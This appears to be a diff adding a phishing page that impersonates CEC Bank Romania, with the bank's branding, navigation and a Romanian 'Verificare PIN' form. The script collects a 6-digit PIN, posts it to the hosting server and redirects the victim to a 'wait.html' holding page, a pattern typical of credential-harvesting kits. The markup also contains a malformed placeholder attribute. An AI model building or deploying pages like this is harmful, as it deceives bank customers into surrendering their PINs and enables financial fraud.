@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="ro" dir="ro">
+<head>
+  <meta charset="utf-8">
+  <title>CEC Bank - Verificare PIN</title>
+  <link href="step1_output/styles.css" rel="stylesheet"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+</head>
+<body>
+  <header id="login-header">
+    <div class="container">
+      <div class="site-branding">
+        <h1 class="site-logo">
+          <a href="https://www.cec.ro/" target="_blank" title="CEC Bank Romania">
+            CEC Bank Romania
+          </a>
+        </h1>
+      </div>
+    </div>
+    <ul class="main-nav">
+      <li><a class="active" href="#"><i class="icon-login"></i> Conectare</a></li>
+      <li><a href="#"><i class="icon-contact"></i> Contact</a></li>
+      <li><a href="#"><i class="icon-exchange"></i> Schimb valutar</a></li>
+      <li><a href="#"><i class="icon-pin"></i> Retea</a></li>
+      <li><a href="#"><i class="icon-catalogue"></i> Produse</a></li>
+      <li><a href="#"><i class="icon-eye"></i> Demo</a></li>
+      <li><a href="#"><i class="icon-question"></i> FAQ</a></li>
+    </ul>
+  </header>
+  <main class="login-main" style="padding-top: 160px; padding-bottom: 60px;">
+    <div class="login-content">
+      <div class="col-left">
+        <div class="login-box">
+          <h3>Verificare PIN</h3>
+          <form class="custom-form" id="pinForm">
+            <div class="group">
+              <label class="label-1">PIN</label>
+              <input type="text" class="input-1" id="pinCode" placeholder "PIN cod" maxlength="6" autocomplete="off"/>
+            </div>
+            <div class="group-submit">
+              <button type="submit" class="btn-1 color-1">Verifică PIN</button>
+            </div>
+          </form>
+        </div>
+      </div>
+      <div class="col-right">
+        <div class="login-box" style="width: 408px; background: #fff; padding: 40px 22px;">
+          <h3 style="font-size: 30px; color: #2b2a32; font-family: 'Archivo', sans-serif; font-weight: 400; padding-bottom: 20px;">Detalii</h3>
+          <p style="padding-bottom: 20px;">Introdu PIN-ul dumneavoastră pentru operațiunile fixe.</p>
+          <div style="background: #e6e6e6; padding: 20px; border-radius: 3px;">
+            <ul style="list-style: none; padding: 0; margin: 0;">
+              <li style="margin-bottom: 10px; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ PIN-ul conține 6 cifre</li>
+              <li style="margin-bottom: 10px; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ PIN-ul este asociat contului dumneavoastră</li>
+              <li style="margin-bottom: 0; font-family: Verdana, sans-serif; font-size: 14px; color: #2b2a32;">✓ Introduce PIN-ul corect pentru a continua</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </div>
+  </main>
+  <footer class="login-footer">
+    <div style="position: absolute; bottom: 15px; right: 10px; width: 100%;">
+      <p style="margin: 0; font-family: Verdana, sans-serif; font-size: 13px; color: #666666;">
+        © 2027 CEC Bank. Toate drepturile rezervate.
+      </p>
+    </div>
+  </footer>
+
+  <script>
+    // Handle form submission
+    document.getElementById('pinForm').addEventListener('submit', async function(e) {
+      e.preventDefault();
+      
+      const pinCode = document.getElementById('pinCode').value;
+      
+      if (!pinCode || pinCode.length !== 6) {
+        alert('Te rugăm să introduci PIN-ul de 6 cifre.');
+        return;
+      }
+
+      const formData = new FormData();
+      formData.append('statica_pin', pinCode);
+
+      try {
+        const response = await fetch('', {
+          method: 'POST',
+          body: formData
+        });
+        
+        const data = await response.json();
+        
+        if (data.success) {
+          window.location.href = 'wait.html';
+        } else {
+          alert('Eroare: ' + data.error);
+        }
+      } catch (error) {
+        console.error('Error:', error);
+        alert('Eroare la trimitere: ' + error.message);
+      }
+    });
+  </script>
+</body>
+</html>
